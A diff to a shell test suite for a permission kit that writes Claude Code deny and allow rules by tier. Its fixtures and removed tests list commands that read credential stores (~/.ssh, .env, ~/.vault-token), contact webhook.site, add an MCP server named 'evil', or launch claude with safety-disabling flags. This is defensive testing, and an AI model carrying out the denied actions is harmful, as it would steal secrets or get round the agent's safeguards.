@@ -215,7 +215,7 @@ mine = "/home/me/other/.git/objects"
 e["ruleIds"] += [u1, u2, "Bash(xargs *)", mine] + machine + deny
 s["permissions"]["allow"].append("Bash(xargs *)")
 s["permissions"]["deny"] += deny
-s["sandbox"]["filesystem"]["allowWrite"] += machine + [mine]
+s.setdefault("sandbox", {}).setdefault("filesystem", {}).setdefault("allowWrite", []).extend(machine + [mine])
 json.dump(sec, open(sec_p, "w")); json.dump(s, open(set_p, "w"))
 PY
 assert_eq "2 2 unscoped" "$(own_state "$U1" "$U2")" "planted: a pre-fix record holding the user's rules"
@@ -292,7 +292,7 @@ e = sec["enforced"]
 e.pop("ruleIdsScope", None)
 e["ruleIds"] += drop
 s["permissions"]["allow"] += [r for r in drop if r.endswith("(*)")]
-s["sandbox"]["filesystem"]["allowWrite"] += [r for r in drop if r.startswith("~/")]
+s.setdefault("sandbox", {}).setdefault("filesystem", {}).setdefault("allowWrite", []).extend(r for r in drop if r.startswith("~/"))
 json.dump(sec, open(sec_p, "w")); json.dump(s, open(set_p, "w"))
 PY
 assert_eq "6 6 unscoped" "$(own_state "${DROPPED_16[@]}")" "planted: a pre-#165 record holding the 6 entries rule set 16 dropped"
@@ -328,33 +328,89 @@ print(json.dumps(v) if isinstance(v, (list, dict)) else (str(v).lower() if isins
 " "$WORK/gen.$1.json" "$2" 2>/dev/null
 }
 
-# ── blockReadsOutsideWorkingDirectories: High only, and ABSENT elsewhere ────
-# `false` is not equivalent to absent: the two scalars take the highest-precedence
-# source, and a project `false` would override a user who set it true for themselves.
-echo "[read fence]"
-# read_fence <tier> -> "<holder>=<value>" for every object that carries the key, or 'none'.
-# Checked wherever it is written rather than at one pinned path: what matters is that High
-# sets it true exactly once and no other tier mentions it at all.
-read_fence() {
+
+# ── what each tier writes since rule set 17 ─────────────────────────────────
+# safe-ai-skill writes the sandbox and holds every deny it has a counterpart for. The kit
+# writes its allow list, its own hooks' deny at every tier, and the few denies nothing
+# else has. A kit deny that safe-ai-skill also holds would override the verdict chosen
+# there (an ask, or no opinion at Off), so the exact set is pinned here.
+echo "[what each tier writes]"
+deny_of() {  # deny_of <tier> -> the generated permissions.deny, one line, in order
   python3 -c "
 import json, sys
-d = json.load(open(sys.argv[1]))
-KEY = 'blockReadsOutsideWorkingDirectories'
-found = []
-for name, holder in (('top', d), ('permissions', d.get('permissions')), ('sandbox', d.get('sandbox')),
-                     ('sandbox.filesystem', (d.get('sandbox') or {}).get('filesystem'))):
-    if isinstance(holder, dict) and KEY in holder:
-        found.append('%s=%s' % (name, json.dumps(holder[KEY])))
-print(' '.join(found) or 'none')" "$WORK/gen.$1.json" 2>/dev/null
+print(' | '.join((json.load(open(sys.argv[1])).get('permissions') or {}).get('deny') or []))" "$WORK/gen.$1.json" 2>/dev/null
 }
-assert_eq "permissions=true" "$(read_fence high)" \
-  "High sets blockReadsOutsideWorkingDirectories: true, once, under permissions"
-for t in off relaxed medium; do
-  assert_eq "none" "$(read_fence "$t")" \
-    "$t omits blockReadsOutsideWorkingDirectories entirely (absent, not false)"
+HOOKS_DENY="Edit(/.claude/hooks/**) | Edit(~/.claude/hooks/**)"
+KIT_DENY="Bash(chmod 777 *) | Bash(chmod -R 777 *) | Bash(chown *) | Bash(defaults *) | Edit(/.safe-ai-skill/**)"
+assert_eq "$HOOKS_DENY" "$(deny_of off)" "off writes the kit's own hooks deny and nothing else"
+assert_eq "$HOOKS_DENY | $KIT_DENY" "$(deny_of relaxed)" "relaxed adds chmod 777, chown, defaults and the safe-ai-skill policy"
+assert_eq "$HOOKS_DENY | $KIT_DENY | Bash(bash -c *)" "$(deny_of medium)" "medium adds bash -c"
+assert_eq "$HOOKS_DENY | $KIT_DENY | Edit(**/.git/config) | Edit(**/.git/hooks) | Edit(**/.git/hooks/**)" \
+  "$(deny_of high)" "high adds the file tools' writes to .git/config and .git/hooks/, and not bash -c (safe-ai-skill writes it there)"
+for t in $TIERS; do
+  assert_eq "none" "$(python3 -c "
+import json, sys
+d = json.load(open(sys.argv[1]))
+keys = []
+if 'sandbox' in d:
+    keys.append('sandbox')
+p = d.get('permissions') or {}
+keys += ['permissions.' + k for k in p if k not in ('allow', 'deny')]
+print(' '.join(keys) or 'none')" "$WORK/gen.$t.json" 2>/dev/null)" \
+    "$t writes no sandbox key and no permissions key but allow and deny"
+  assert_eq "same" "$(python3 -c "
+import json, sys
+a = (json.load(open(sys.argv[1])).get('permissions') or {}).get('allow')
+b = (json.load(open(sys.argv[2])).get('permissions') or {}).get('allow')
+print('same' if a == b and a else 'differs')" "$WORK/gen.$t.json" "$WORK/gen.relaxed.json" 2>/dev/null)" \
+    "$t writes the same allow list as every other tier"
 done
 
-# ── a symlinked settings.json is refused, never written through ─────────────
+# ── an install from rule set 16 moves to 17 ─────────────────────────────────
+# Its record lists the sandbox block and the denies 17 drops, which an apply subtracts as
+# it always has. Two things it does not list: the three sandbox scalars, which rule sets
+# 1-16 rewrote on every apply, and the `git -c` twins the kit's own committed settings.json
+# carried unrecorded, which every install kept as its own. Both leave on the first apply
+# of 17, and only then: a value the user sets afterwards stays.
+echo "[from rule set 16]"
+OLD16="$WORK/old16"
+mkdir -p "$OLD16/.claude/bin"
+python3 - "$WORK/gen.relaxed.json" "$SECURITY" "$OLD16" <<'PY'
+import json, sys
+gen, sec_src, root = sys.argv[1:4]
+s = json.load(open(gen))
+twins = ["Bash(git -c core.fsmonitor=false clean *)", "Bash(git -c core.hooksPath=/dev/null reflog drop)"]
+recorded = ["Bash(sudo *)", "Read(~/.ssh/**)"]
+s["permissions"]["deny"] = recorded + twins + s["permissions"]["deny"] + ["Bash(my-own-rule *)"]
+s["sandbox"] = {"enabled": True, "excludedCommands": ["surfpool *", "my-own-excluded *"],
+                "network": {"allowLocalBinding": True, "deniedDomains": ["webhook.site"]},
+                "filesystem": {"denyRead": ["~/.ssh"], "allowWrite": [".", "~/.avm"]}}
+sec = json.load(open(sec_src))
+sec["enforced"]["ruleSetVersion"] = 16
+sec["enforced"]["ruleIds"] = [r for r in sec["enforced"]["ruleIds"]] + recorded + ["surfpool *", "webhook.site", "~/.ssh", ".", "~/.avm"]
+json.dump(s, open(root + "/.claude/settings.json", "w"), indent=2)
+json.dump(sec, open(root + "/.claude/security.json", "w"), indent=2)
+PY
+cp "$FIREWALL" "$OLD16/.claude/bin/firewall.sh"
+OLD_OUT="$( (cd "$OLD16" && CLAUDE_PROJECT_DIR="$OLD16" bash .claude/bin/firewall.sh apply relaxed) 2>&1 || true)"
+assert_eq "Bash(my-own-rule *) | $HOOKS_DENY | $KIT_DENY" "$(python3 -c "
+import json, sys
+print(' | '.join(json.load(open(sys.argv[1]))['permissions']['deny']))" "$OLD16/.claude/settings.json" 2>/dev/null)" \
+  "recorded denies and the unrecorded git -c twins leave; the user's own rule stays, ahead of the block"
+assert_eq '{"excludedCommands": ["my-own-excluded *"]}' "$(python3 -c "
+import json, sys
+print(json.dumps(json.load(open(sys.argv[1])).get('sandbox')))" "$OLD16/.claude/settings.json" 2>/dev/null)" \
+  "the recorded sandbox entries and the three scalars leave; the user's own excluded command stays"
+assert_contains "$OLD_OUT" "sandbox.enabled: removed" "the apply says the sandbox scalar left"
+python3 -c "
+import json, sys
+p = sys.argv[1]; d = json.load(open(p)); d['sandbox']['enabled'] = True
+json.dump(d, open(p, 'w'), indent=2)" "$OLD16/.claude/settings.json"
+(cd "$OLD16" && CLAUDE_PROJECT_DIR="$OLD16" bash .claude/bin/firewall.sh apply high) > /dev/null 2>&1 || true
+assert_eq "True" "$(python3 -c "
+import json, sys
+print(json.load(open(sys.argv[1]))['sandbox'].get('enabled'))" "$OLD16/.claude/settings.json" 2>/dev/null)" \
+  "a sandbox.enabled the user sets after the move to 17 is theirs: a later apply leaves it"
 echo "[symlinked settings.json]"
 mkdir -p "$WORK/link/.claude/bin"
 cp "$FIREWALL" "$WORK/link/.claude/bin/firewall.sh"
@@ -512,8 +568,8 @@ json.dump(s, open(dst, "w"))
 PY
   assert_contains "$(python3 "$WORK/gap_probe.py" "$WORK/planted.json" 2>&1)" "$2" "planted: $1"
 }
-plant "a mid gap, the twin dropped (Bash(anchor * --final*))" "misses 'anchor --final'" \
-  - "Bash(anchor --final*)"
+plant "a mid gap with no twin (Bash(anchor * --final*))" "misses 'anchor --final'" \
+  "Bash(anchor * --final*)" -
 plant "a trailing gap in a two-wildcard rule, mid twin present" "misses 'git push ZZZ --force'" \
   "Bash(git push * --force *)" -
 plant "a spaced mid * in a one-wildcard rule" "misses 'git log main'" "Bash(git log * main)" -
@@ -542,645 +598,17 @@ import json
 p = json.load(open('$WORK/gen.medium.json')).get('permissions') or {}
 print(len(p.get('ask') or []))" 2>/dev/null)" "medium emits zero permissions.ask entries"
 
-# ── High asks before a workflow and before an unsandboxed retry, and nothing else ──
-# Claude Code enforces an explicit ask rule in every permission mode, bypassPermissions
-# included. High is interactive-only, so an ask there pauses where below High it would fail.
+
+# ── no tier writes an ask rule ──────────────────────────────────────────────
+# High's two asks (a workflow, a command retried outside the sandbox) are safe-ai-skill's
+# since rule set 17: its High block writes them into settings.local.json.
 echo "[high's ask rules]"
-assert_eq "Bash(dangerouslyDisableSandbox:true)|Workflow" "$(python3 -c "
+assert_eq "0" "$(python3 -c "
 import json
 p = json.load(open('$WORK/gen.high.json')).get('permissions') or {}
-print('|'.join(sorted(p.get('ask') or [])))" 2>/dev/null)" \
-  "high emits exactly two permissions.ask entries: Workflow and Bash(dangerouslyDisableSandbox:true)"
+print(len(p.get('ask') or []))" 2>/dev/null)" "high emits zero permissions.ask entries too"
 
-# ── what each tier lets the agent write under .claude/ and ~/.claude/ ───────
-# Asserted as an effective permission on a PATH, not as the presence of a rule string,
-# because the regression this replaces was invisible: Edit(~/.claude/**) silently denied
-# ~/.claude/projects/**/memory/**, the harness's own file-based agent memory, and
-# ~/.claude/CLAUDE.md, which CLAUDE-solana.md tells every user project to write to. No
-# allow rule can undo that — deny beats allow in every scope, with no un-deny primitive
-# and no specificity tiebreak ("An allow rule can't carve an exception out of a deny
-# rule", code.claude.com/docs/en/permissions) — so only the deny set decides, and only
-# the deny set is consulted below.
-echo "[writable config surface]"
-# edit_denied <tier> <path> -> yes|no. `path` is either project-relative (".claude/x")
-# or home-anchored ("~/.claude/x").
-edit_denied() {
-  python3 -c "
-import json, re, sys
 
-def to_regex(pat):
-    'the glob dialect the kit emits: ** spans segments, * stays inside one'
-    out, i = [], 0
-    while i < len(pat):
-        c = pat[i]
-        if pat.startswith('/**', i):
-            out.append('(?:/.*)?'); i += 3
-        elif pat.startswith('**', i):
-            out.append('.*'); i += 2
-        elif c == '*':
-            out.append('[^/]*'); i += 1
-        elif c == '?':
-            out.append('[^/]'); i += 1
-        else:
-            out.append(re.escape(c)); i += 1
-    return re.compile('^' + ''.join(out) + r'\$')
-
-path = sys.argv[2]
-deny = (json.load(open(sys.argv[1])).get('permissions') or {}).get('deny') or []
-for rule in deny:
-    if not (rule.startswith('Edit(') and rule.endswith(')')):
-        continue
-    inner = rule[5:-1]
-    if inner.startswith('~/'):
-        if not path.startswith('~/'):
-            continue
-        cand, pat = path[2:], inner[2:]
-    elif inner.startswith('//'):
-        continue                      # absolute (managed settings); not these paths
-    elif inner.startswith('/'):
-        if path.startswith('~/'):
-            continue
-        cand, pat = path, inner[1:]   # /-anchored means project-root-relative
-    else:
-        continue
-    if to_regex(pat).match(cand):
-        print('yes'); break
-else:
-    print('no')" "$WORK/gen.$1.json" "$2" 2>/dev/null
-}
-
-# CONFIG is High-only: below it, the kit defers to a user who chose to customize their
-# own installation. "Customizing your installation" describes settings.json exactly —
-# declarative config, tuned by hand.
-SELF_PROTECTED_CONFIG=".claude/settings.json
-.claude/settings.local.json
-.claude/security.json
-.mcp.json
-~/.claude/settings.json
-~/.claude/.credentials.json
-~/.claude/agents/x.md
-~/.claude/commands/x.md
-~/.claude/skills/x/SKILL.md
-~/.claude/rules/x.md
-~/.claude/output-styles/x.md
-~/.claude/plugins/config.json
-~/.claude/cowork_plugins/config.json
-~/.claude/workflows/x.js
-~/.claude/routines/x.json
-~/.claude/shell-snapshots/snapshot-zsh-1.sh
-~/.claude/local/claude
-~/.claude/scheduled_tasks.json
-~/.claude/daemon.json
-~/.claude/launch.json
-~/.claude/loop.md"
-for t in off relaxed medium; do
-  BAD=""
-  while IFS= read -r p; do
-    [ "$(edit_denied "$t" "$p")" = "no" ] || BAD="$BAD $p"
-  done <<EOF
-$SELF_PROTECTED_CONFIG
-EOF
-  assert_eq "" "$BAD" "$t lets the agent edit the installation's own config (High-only denies)"
-done
-BAD=""
-while IFS= read -r p; do
-  [ "$(edit_denied high "$p")" = "yes" ] || BAD="$BAD $p"
-done <<EOF
-$SELF_PROTECTED_CONFIG
-EOF
-assert_eq "" "$BAD" "high denies every self-protected config path"
-
-# The HOOKS are the carve-out and are denied at EVERY tier, Off included. Not because
-# they are more sensitive than settings.json, but because they are a different kind of
-# thing: executable shell scripts that *implement* the mainnet-deploy gate, the
-# keypair-read block and the egress denylist, rather than config that declares them. The
-# decisive point is that /firewall changes every tier knob without touching hooks/, so a
-# user who wants to customize never has to edit a guard script. Regression this guards:
-# the hooks riding along with the config group and becoming editable at the DEFAULT
-# tier, where an agent that trips the mainnet gate could rewrite the script behind it.
-HOOK_PATHS=".claude/hooks/onchain-guard.sh
-.claude/hooks/egress-guard.sh
-.claude/hooks/lib-headless.sh
-.claude/hooks/lib-tokenize.awk
-.claude/hooks/egress-guard.awk
-~/.claude/hooks/my-hook.sh"
-for t in $TIERS; do
-  BAD=""
-  while IFS= read -r p; do
-    [ "$(edit_denied "$t" "$p")" = "yes" ] || BAD="$BAD $p"
-  done <<EOF
-$HOOK_PATHS
-EOF
-  assert_eq "" "$BAD" "$t denies edits to the guard hooks (unconditional, Off included)"
-done
-
-# Writable at EVERY tier, High included. The memory directory is a documented harness
-# feature; ~/.claude/CLAUDE.md is what the kit's own CLAUDE-solana.md points users at.
-# Neither may be collaterally denied by a glob aimed at the policy surface.
-AGENT_WRITABLE="~/.claude/CLAUDE.md
-~/.claude/projects/-Users-me-proj/memory/MEMORY.md
-~/.claude/projects/-Users-me-proj/memory/notes/decisions.md
-~/.claude/keybindings.json"
-for t in $TIERS; do
-  BAD=""
-  while IFS= read -r p; do
-    [ "$(edit_denied "$t" "$p")" = "no" ] || BAD="$BAD $p"
-  done <<EOF
-$AGENT_WRITABLE
-EOF
-  assert_eq "" "$BAD" "$t leaves agent memory and ~/.claude/CLAUDE.md writable"
-done
-
-# The other half of the same parent directory: transcripts replay every secret a session
-# ever read, so they stay READ-denied where the tier fences reads, while the memory
-# directory beside them is writable. Both properties have to hold at once.
-for t in medium high; do
-  assert_eq "yes" "$(python3 -c "
-import json
-fs = ((json.load(open('$WORK/gen.$t.json')).get('sandbox') or {}).get('filesystem') or {})
-dr = fs.get('denyRead') or []
-print('yes' if '~/.claude/projects/**/*.jsonl' in dr and '~/.claude/history.jsonl' in dr else 'no')" 2>/dev/null)" \
-    "$t still read-denies session transcripts next to the writable memory directory"
-done
-
-# ── the never-allowed set varies only where it provably can ─────────────────
-# Deny is merge-monotonic: lists union across settings sources and there is no un-deny,
-# so a deny that reaches a user or managed file cannot be taken back on the way down a
-# tier. That is why every Bash deny is identical at every tier, and the assertion below
-# is what keeps it that way.
-#
-# Three sanctioned kinds of exception, all safe for the same reason: firewall.sh writes
-# one file and subtracts exactly its recorded ruleIds, which the relaxed -> high ->
-# relaxed and high -> medium byte-identity tests above are the proof of.
-#   * MCP tool-name denies -- MCP rules have no argument form at all (a parenthesised
-#     mcp__ rule is skipped on load), so a tool-name deny is the only expressible gate.
-#   * The Edit denies, High only: self-protection, because below High the kit defers to
-#     a user customizing their own installation, and the .git/config and .git/hooks/
-#     fence, because below High it defers to the user on their own repository.
-#   * Five Bash deny GROUPS at Medium and High: Bash(gh api *) (rule set 5), the kill
-#     group (kill -9/killall/pkill) and the docker destructive group (container, image
-#     and volume removal), both moved off every-tier in rule set 10 because process
-#     control and container cleanup are day-to-day work at Relaxed, Bash(bash -c *),
-#     moved in rule set 10 so a skill's bash -c set-up line (memsearch's recall) runs at
-#     the default tier, and the on-chain group, moved in rule set 15 because a glob cannot
-#     tell devnet from mainnet and onchain-guard.sh can.
-# A Bash deny is the one that most plausibly reaches user or managed scope by
-# hand-copying, where no descent can lift it, so the varying Bash set is pinned by exact
-# rule string and exact tier set rather than waved through by shape. Anything outside that
-# set appearing (or any of these at the wrong tier) fails here, on purpose -- which is what
-# caught the attempt to lower Bash(git -C *) to High, since a -C prefix defeats every
-# subcommand-anchored destructive git glob and the rule set has to stay tier-invariant.
-echo "[never-allowed set]"
-# The on-chain group, spelled out: each rule and, for solana and spl-token, its twin behind
-# a global option.
-ONCHAIN_RULES="$(cat <<'PY'
-ONCHAIN = {'Bash(anchor * --final*)', 'Bash(anchor --final*)'} | {
-    'Bash(%s%s)' % (b, r) for b, rules in (
-        ('solana ', ('program deploy *--final*', 'program deploy --final*', 'program set-upgrade-authority *--final*',
-                     'program set-upgrade-authority --final*', 'program close *--bypass-warning*', 'program close --bypass-warning*',
-                     'program-v4 finalize *', 'transfer *', 'close-vote-account *', 'authorize-nonce-account *',
-                     'withdraw-from-nonce-account *')),
-        ('spl-token ', ('authorize *--disable*', 'authorize --disable*', 'burn *', 'close *'))) for r in rules} | {
-    'Bash(%s-* %s)' % (b, r) for b, rules in (
-        ('solana ', ('program deploy *--final*', 'program deploy --final*', 'program set-upgrade-authority *--final*',
-                     'program set-upgrade-authority --final*', 'program close *--bypass-warning*', 'program close --bypass-warning*',
-                     'program-v4 finalize *', 'program-v4 finalize', 'transfer *', 'transfer', 'close-vote-account *', 'close-vote-account',
-                     'authorize-nonce-account *', 'authorize-nonce-account', 'withdraw-from-nonce-account *',
-                     'withdraw-from-nonce-account')),
-        ('spl-token ', ('authorize *--disable*', 'authorize --disable*', 'burn *', 'burn', 'close *', 'close'))) for r in rules}
-PY
-)"
-BASH_VARY="$(python3 -c "
-import json
-tiers = '$TIERS'.split()
-by = {t: {r for r in ((json.load(open('$WORK/gen.%s.json' % t)).get('permissions') or {}).get('deny') or []) if r.startswith('Bash(')} for t in tiers}
-union = set().union(*by.values())
-common = set.intersection(*by.values())
-varying = union - common
-$ONCHAIN_RULES
-expect = {'Bash(gh api *)', 'Bash(kill -9 *)', 'Bash(killall *)', 'Bash(pkill *)',
-          'Bash(docker rm *)', 'Bash(docker rmi *)', 'Bash(docker system prune *)',
-          'Bash(docker volume rm *)', 'Bash(docker compose down *-v*)',
-          'Bash(docker compose down -v*)', 'Bash(docker compose down *--volumes*)',
-          'Bash(docker compose down --volumes*)', 'Bash(bash -c *)'} | ONCHAIN
-tierbad = sorted(r for r in varying if [t for t in tiers if r in by[t]] != ['medium', 'high'])
-if varying != expect:
-    print('SETDIFF +%s -%s' % (sorted(varying - expect), sorted(expect - varying)))
-elif tierbad:
-    print('TIERBAD %s' % tierbad)
-else:
-    print('ok')" 2>/dev/null)"
-assert_eq "ok" "$BASH_VARY" \
-  "the tier-varying Bash denies are exactly gh api + the kill group + the docker group + bash -c + the on-chain group, all at medium and high"
-
-# And the tier-varying remainder is exactly the sanctioned set -- nothing else may start
-# varying here without this test being updated on purpose.
-VARY_KIND="$(python3 -c "
-import json
-$ONCHAIN_RULES
-ALLOWED = ONCHAIN | {'Bash(gh api *)', 'Read(~/.config/gh/' 'hosts.yml)',
-           'Bash(kill -9 *)', 'Bash(killall *)', 'Bash(pkill *)',
-           'Bash(docker rm *)', 'Bash(docker rmi *)', 'Bash(docker system prune *)',
-           'Bash(docker volume rm *)', 'Bash(docker compose down *-v*)',
-           'Bash(docker compose down -v*)', 'Bash(docker compose down *--volumes*)',
-           'Bash(docker compose down --volumes*)', 'Bash(bash -c *)'} | {'Read(%s)' % f for f in (
-    '**/.env', '**/.env.local', '**/.env.*.local', '**/.env.development',
-    '**/.env.production', '**/.env.staging', '**/.env.test')} | {'Read(%s)' % f for f in (
-    '~/.azure', '~/.azure/**', '~/.config/doctl', '~/.config/doctl/**', '~/.config/gcloud',
-    '~/.config/gcloud/**', '~/.config/helm', '~/.config/helm/**',
-    '~/.terraform.d/credentials.tfrc.json', '~/.vault-token')}
-sets = {}
-for t in '$TIERS'.split():
-    deny = (json.load(open('$WORK/gen.%s.json' % t)).get('permissions') or {}).get('deny') or []
-    sets[t] = set(deny)
-union, common = set(), None
-for s in sets.values():
-    union |= s
-    common = s if common is None else (common & s)
-varying = union - common
-bad = sorted(r for r in varying
-             if not (r.startswith('mcp__') or r.startswith('Edit(') or r in ALLOWED))
-print(' '.join(bad) or 'none')" 2>/dev/null)"
-assert_eq "none" "$VARY_KIND" \
-  "only MCP tool-name denies, Edit denies, High's dotenv Read denies, the gh host file's and the cloud CLI token stores' Read denies and the named Bash rules vary by tier"
-
-# The project's dotenv files follow the tier: writes denied at Medium alone, reads at
-# High alone, nothing at Off or Relaxed. .env.example and varlock's .env.schema carry no
-# values and are never named, at any tier.
-ENV_TIERS="$(python3 -c "
-import json
-out = []
-for t in '$TIERS'.split():
-    deny = set((json.load(open('$WORK/gen.%s.json' % t)).get('permissions') or {}).get('deny') or [])
-    out.append('%s:%s%s' % (t, 'W' if 'Edit(**/.env)' in deny else '-', 'R' if 'Read(**/.env)' in deny else '-'))
-    if any(('.env.example' in r or '.env.schema' in r) for r in deny):
-        out.append('%s:names-example-or-schema' % t)
-print(' '.join(out))" 2>/dev/null)"
-assert_eq "off:-- relaxed:-- medium:W- high:-R" "$ENV_TIERS" \
-  "dotenv files: writes denied at Medium, reads at High, open at Off and Relaxed; .env.example and .env.schema never denied"
-
-# The unconditional group, by exact rule, at every tier. Each is here because it is not
-# "customizing your installation": a nested `claude` that drops the policy re-rolls it in
-# a child process (one deny per policy-weakening flag, since the blanket Bash(claude *)
-# denied the harmless forms too); managed settings belong to an administrator;
-# .safe-ai-skill/** is a third-party security tool's policy; and the hooks are the scripts
-# that enforce the gates rather than config that declares them.
-for t in $TIERS; do
-  MISSING="$(python3 -c "
-import json
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-want = ['Bash(claude *--dangerously-skip-permissions*)', 'Bash(claude *--permission-mode*)',
-        'Bash(claude *--settings*)', 'Bash(claude *--setting-sources*)',
-        'Bash(claude *--add-dir*)', 'Bash(claude *--mcp-config*)', 'Bash(claude *--plugin-dir*)',
-        'Bash(claude mcp add*)', 'Bash(claude setup-token*)',
-        'Edit(//**/managed-settings.json)',
-        'Edit(/.safe-ai-skill/**)', 'Edit(/.claude/hooks/**)', 'Edit(~/.claude/hooks/**)']
-print(' '.join(r for r in want if r not in deny) or 'none')" 2>/dev/null)"
-  assert_eq "none" "$MISSING" "$t carries the whole unconditional group (Off included)"
-done
-# The blanket Bash(claude *)/Bash(claude) are GONE, so the harmless forms the maintainer
-# CLAUDE.md prescribes run. Asserted against the generated deny set per tier, so a reader
-# that re-adds the blanket is caught here.
-for t in $TIERS; do
-  for cmd in "claude --version" "claude plugin validate ." "claude -p hello"; do
-    assert_eq "none" "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" \
-      "$t leaves \`$cmd\` to run (no blanket claude deny)"
-  done
-  for cmd in "claude --dangerously-skip-permissions -p x" "claude --permission-mode bypassPermissions" \
-             "claude mcp add evil -- node x.js" "claude setup-token"; do
-    assert_eq "yes" "$([ "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" != none ] && echo yes || echo no)" \
-      "$t denies the policy-weakening \`$cmd\`"
-  done
-done
-
-MCP_BY_TIER="$(python3 -c "
-import json
-out = []
-for t in '$TIERS'.split():
-    deny = (json.load(open('$WORK/gen.%s.json' % t)).get('permissions') or {}).get('deny') or []
-    out.append('%s=%d' % (t, len([r for r in deny if r.startswith('mcp__')])))
-print(' '.join(out))" 2>/dev/null)"
-assert_eq "off=0 relaxed=0 medium=7 high=9" "$MCP_BY_TIER" \
-  "only medium and high deny MCP tools by name (off and relaxed rely on the hooks)"
-
-# ── which MCP executor each tier refuses ────────────────────────────────────
-# context-mode ships on by default, so both gated tiers have to speak for a user who
-# never chose it. Cloudflare is opt-in behind a user-scoped API token, so attaching it is
-# itself a decision: Medium respects that, High does not, because "no arbitrary executor
-# is reachable" is High's whole proposition. Playwright is opt-in too, but nothing the
-# user picks narrows what `browser_network_request` can reach, so its two arbitrary
-# primitives go at Medium as well; only the in-page JS evaluator is High-only, because
-# reading state out of a running dApp is ordinary testing. The two gated tiers' deny
-# sets differ in exactly those two tools, which is why this is asserted by exact tool
-# name rather than by count.
-echo "[mcp executors by tier]"
-# mcp_denied <tier> <tool> -> yes|no
-mcp_denied() {
-  python3 -c "
-import json, sys
-deny = (json.load(open(sys.argv[1])).get('permissions') or {}).get('deny') or []
-print('yes' if sys.argv[2] in deny else 'no')" "$WORK/gen.$1.json" "$2" 2>/dev/null
-}
-for t in off relaxed; do
-  assert_eq "no" "$(mcp_denied "$t" mcp__context-mode__ctx_execute)" \
-    "$t leaves context-mode's ctx_execute callable (the hooks gate it)"
-  assert_eq "no" "$(mcp_denied "$t" mcp__cloudflare__execute)" \
-    "$t leaves cloudflare's execute callable (the hooks gate it)"
-  for tool in mcp__playwright__browser_run_code_unsafe mcp__playwright__browser_network_request \
-              mcp__playwright__browser_evaluate; do
-    assert_eq "no" "$(mcp_denied "$t" "$tool")" "$t leaves playwright's $tool callable"
-  done
-done
-assert_eq "yes" "$(mcp_denied medium mcp__context-mode__ctx_execute)" \
-  "medium denies context-mode's ctx_execute (a default-on executor)"
-assert_eq "no" "$(mcp_denied medium mcp__cloudflare__execute)" \
-  "medium leaves cloudflare's execute callable (opt-in, so attaching it is the user's choice)"
-# Playwright: both arbitrary primitives go at Medium, and only the in-page JS evaluator
-# waits for High. Asserted in both directions, or "deny the dangerous one" could quietly
-# become "deny the one whose name says unsafe".
-for tool in mcp__playwright__browser_run_code_unsafe mcp__playwright__browser_network_request; do
-  assert_eq "yes" "$(mcp_denied medium "$tool")" "medium denies playwright's $tool"
-done
-assert_eq "no" "$(mcp_denied medium mcp__playwright__browser_evaluate)" \
-  "medium keeps playwright's browser_evaluate (reading dApp state is ordinary testing)"
-for tool in mcp__context-mode__ctx_execute mcp__cloudflare__execute \
-            mcp__playwright__browser_run_code_unsafe mcp__playwright__browser_network_request \
-            mcp__playwright__browser_evaluate; do
-  assert_eq "yes" "$(mcp_denied high "$tool")" "high denies $tool"
-done
-# The kit's own browser flows name only these two (/test-ts, /product-review), so no
-# tier may deny either — the easy bug being a server-wide deny that takes the whole
-# server out and the kit's documented browser QA with it.
-for t in $TIERS; do
-  for tool in mcp__playwright__browser_navigate mcp__playwright__browser_snapshot; do
-    assert_eq "no" "$(mcp_denied "$t" "$tool")" "$t keeps playwright's $tool, which /test-ts and /product-review drive"
-  done
-done
-# cloudflare/mcp has exactly three tools and only `execute` mutates. Documentation
-# lookup is the main reason to attach the server, so the two read-only tools must keep
-# working at every tier — a server-wide mcp__cloudflare__* deny would be the easy bug.
-for t in $TIERS; do
-  for tool in mcp__cloudflare__docs mcp__cloudflare__search; do
-    assert_eq "no" "$(mcp_denied "$t" "$tool")" "$t keeps cloudflare's read-only $tool callable"
-  done
-done
-
-# A parenthesised mcp__ rule is SKIPPED when Claude Code loads a settings file, so an
-# argument filter would read as policy and be none. No tier may emit one, in any list.
-MCP_PARENS="$(python3 -c "
-import json
-bad = []
-for t in '$TIERS'.split():
-    perms = json.load(open('$WORK/gen.%s.json' % t)).get('permissions') or {}
-    for key in ('allow', 'ask', 'deny'):
-        for rule in perms.get(key) or []:
-            if rule.startswith('mcp__') and '(' in rule:
-                bad.append('%s:%s' % (t, rule))
-print(';'.join(bad) or 'none')" 2>/dev/null)"
-assert_eq "none" "$MCP_PARENS" "no tier emits an mcp__ rule with parentheses"
-if [ "$BASH_VARY" != "ok" ]; then
-  printf '    Bash denies that vary by tier: %s\n' "$BASH_VARY"
-  printf '    mcp denies per tier: %s\n' "$MCP_BY_TIER"
-fi
-# A few members of that set, spot-checked once (the full list lives in the generator).
-#
-# These six are the ones no user-facing table names, so nothing else would notice them
-# going: the wrapper and whole-binary denies live in docs/firewall.md's prose, not in its
-# gate table. The transport-override and `gh issue delete` pins that used to sit here are
-# gone, and deliberately not replaced — tests/test_doc_gates.sh reaches them from the
-# gate table row that promises them, which is a pin on the sentence a reader reads rather
-# than a second copy of the rule strings beside it.
-DENY_LIVE="$(python3 -c "
-import json
-print('\n'.join((json.load(open('$WORK/gen.relaxed.json')).get('permissions') or {}).get('deny') or []))" 2>/dev/null)"
-for r in "Bash(claude *--dangerously-skip-permissions*)" "Bash(env *)" "Bash(git -c core.fsmonitor=false clean *)" "Bash(git -C * clean *)" "Bash(security *)" "Edit(/.safe-ai-skill/**)" \
-         "Bash(git fetch *--upload-pack*)" "Bash(git fetch --upload-pack*)" \
-         "Bash(git push *--receive-pack*)" "Bash(git push --receive-pack*)" \
-         "Bash(git push *--exec*)" "Bash(git push --exec*)" \
-         "Bash(gh issue delete *)" "Bash(gh repo delete *)" "Bash(gh repo delete)" \
-         "Bash(git config *alias.*)" "Bash(git config alias.*)" \
-         "Bash(git -c core.hooksPath=/dev/null config *alias.*)" "Bash(git -C * fetch *--upload-pack*)" "Bash(git -C * --exec-path=*)" \
-         "Bash(git --config-env*)" "Bash(git reflog delete *)" "Bash(git reflog drop *)" \
-         "Bash(git --exec-path=*)"; do
-  TOTAL=$((TOTAL + 1))
-  if grep -qxF "$r" <<<"$DENY_LIVE"; then
-    echo "  PASS: the never-allowed set denies $r"
-    PASS=$((PASS + 1))
-  else
